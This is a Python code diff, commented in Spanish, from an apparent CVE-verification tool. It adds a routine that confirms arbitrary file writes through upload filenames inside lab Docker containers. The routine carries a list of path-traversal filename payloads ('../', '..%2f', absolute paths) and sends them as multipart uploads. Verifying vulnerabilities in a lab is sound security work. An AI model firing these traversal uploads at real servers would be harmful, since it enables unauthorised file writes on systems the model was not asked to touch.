@@ -3848,6 +3848,82 @@ def verify_generic_command_injection(
             lab.teardown()
 
 
+def _attempt_write_path_traversal_via_upload(
+    lab, container: str, base_url: str, endpoint: str,
+    parameters, http_method: str, step: Callable[[str], None],
+    max_wait_s: float = 60.0,
+) -> Optional["WpVerifyResult"]:
+    """Primitivo de ESCRITURA para path-traversal (CWE-22/CWE-73 vía nombre de fichero no
+    saneado en un endpoint de subida): sube un fichero cuyo NOMBRE contiene secuencias
+    '../' y comprueba, vía `docker exec` dentro del propio contenedor del objetivo, si el
+    contenido aterrizó FUERA del directorio de subida esperado, en una ruta absoluta
+    elegida por el atacante.
+
+    Gap real (confirmado en vivo con CVE-2026-85684/marker — FastAPI, upload handler que
+    escribe en disco con el `file.filename` del atacante sin sanear, CVSS 8.8): el resto
+    de `verify_generic_path_traversal` SOLO sabe comprobar el primitivo de LECTURA
+    (planta un canario antes de atacar, luego manda GETs con '../' esperando leerlo de
+    vuelta). Ningún GET puede confirmar una vulnerabilidad de ESCRITURA por nombre de
+    fichero — hace falta un POST multipart real cuyo nombre de fichero contenga la
+    secuencia de traversal, y comprobar DESPUÉS si el contenido aparece en disco donde el
+    atacante lo pidió, no donde el handler de subida pretendía guardarlo. Sin este
+    primitivo, cualquier CVE con esta forma (subida de ficheros + CWE-22/73 de escritura,
+    no solo marker) siempre caía en el camino de lectura, que nunca podía tener éxito sin
+    importar qué endpoint/parámetro adivinara el LLM.
+
+    Devuelve un `WpVerifyResult` con `verified=True` si se confirma la escritura fuera del
+    directorio esperado, o `None` si no se confirma (el llamador decide si sigue con el
+    primitivo de lectura como respaldo)."""
+    file_param = _pick_param(parameters, _FILE_UPLOAD_HINTS) or "file"
+    secret = _token()[:16]
+    target_name = f"binoracle_writetrav_{secret}.txt"
+    target_abs = f"/tmp/{target_name}"
+    depths = (1, 2, 3, 4, 6, 8)
+    candidates = [target_abs]
+    candidates += [("../" * n) + target_name for n in depths]
+    candidates += [("..%2f" * n) + target_name for n in depths]
+    candidates += [("..%2F" * n) + target_name for n in depths]
+    candidates += ["/" + target_name, "//" + target_name]
+
+    base_params = dict(parameters) if isinstance(parameters, dict) else {}
+    _w0 = time.time()
+    tried: list = []
+    for fname in candidates:
+        if time.time() - _w0 >= max_wait_s:
+            step("  path-traversal/write: presupuesto agotado durante el fuzz de nombre de fichero")
+            break
+        files = {file_param: (fname, secret, "text/plain")}
+        try:
+            _resp = _http_request((http_method or "POST").upper(),
+                                  base_url.rstrip("/") + endpoint,
+                                  timeout=15, data=base_params, files=files)
+            _status = getattr(_resp, "status_code", 0)
+        except Exception as e:
+            tried.append({"fichero": fname, "error": str(e)[:100]})
+            continue
+        time.sleep(0.3)
+        r = lab.sh("exec", container, "sh", "-c", f"cat {target_abs} 2>/dev/null")
+        tried.append({"fichero": fname, "status_subida": _status})
+        if r.returncode == 0 and secret in (r.stdout or ""):
+            res = WpVerifyResult()
+            res.verified = True
+            res.ok = True
+            res.confidence = "confirmed"
+            res.detail = (f"VERIFICADO: la subida con nombre de fichero '{fname}' escribió "
+                          f"el contenido FUERA del directorio de subida, en la ruta absoluta "
+                          f"{target_abs} (confirmado vía docker exec dentro del contenedor "
+                          f"real) — escritura de fichero arbitraria por path traversal en el "
+                          f"nombre de fichero subido.")
+            res.evidence.update({"bypass_type": "write-path-traversal-upload",
+                                 "filename_payload": fname, "file_param": file_param,
+                                 "target_abs_path": target_abs, "endpoint": endpoint,
+                                 "intentos": tried})
+            step(f"  path-traversal/write: VERIFICADO — '{fname}' escribió en {target_abs}")
+            return res
+    step(f"  path-traversal/write: no confirmado tras {len(tried)} nombre(s) de fichero con traversal")
+    return None
+
+
 def verify_generic_path_traversal(
     source_dir: str, endpoint: str, http_method: str, parameters,
     path_param_hint: str = "", on_step: Optional[Callable[[str], None]] = None,
@@ -4004,6 +4080,29 @@ def verify_generic_path_traversal(
                     custom_headers.setdefault("Authorization", f"Bearer {_auth_res}")
             else:
                 step("WARN: auth_required pero no se pudo autenticar — continuando sin auth")
+
+        # Primitivo de ESCRITURA (ver _attempt_write_path_traversal_via_upload arriba):
+        # se prueba ANTES del canario de lectura cuando la forma de la peticion es un
+        # POST con un parametro/endpoint de subida de ficheros -- un GET con '../' nunca
+        # puede confirmar una vulnerabilidad de escritura por nombre de fichero no
+        # saneado (CVE-2026-85684/marker confirmado en vivo). Si no se confirma, se sigue
+        # con el flujo de lectura normal sin tocarlo (fallback, no sustituye nada).
+        _is_upload_shape = (
+            (http_method or "").upper() == "POST" and
+            bool(_pick_param(parameters, _FILE_UPLOAD_HINTS) or
+                 any(h in (endpoint or "").lower() for h in ("upload", "import", "attach")))
+        )
+        if _is_upload_shape:
+            step("  path-traversal: forma de subida de fichero detectada (POST + parametro/"
+                 "endpoint de upload) — probando primitivo de ESCRITURA (nombre de fichero "
+                 "con '../') antes del primitivo de lectura")
+            _write_res = _attempt_write_path_traversal_via_upload(
+                lab, container, base_url, endpoint, parameters, http_method, step)
+            if _write_res is not None:
+                return _write_res
+            step("  path-traversal/write: no confirmado — probando primitivo de lectura "
+                 "como respaldo")
+
         secret = _token() * 4
         canary_path = f"/tmp/binoracle_canary_{_token()}.txt"
         # Captura: servidor arrancado, antes del ataque
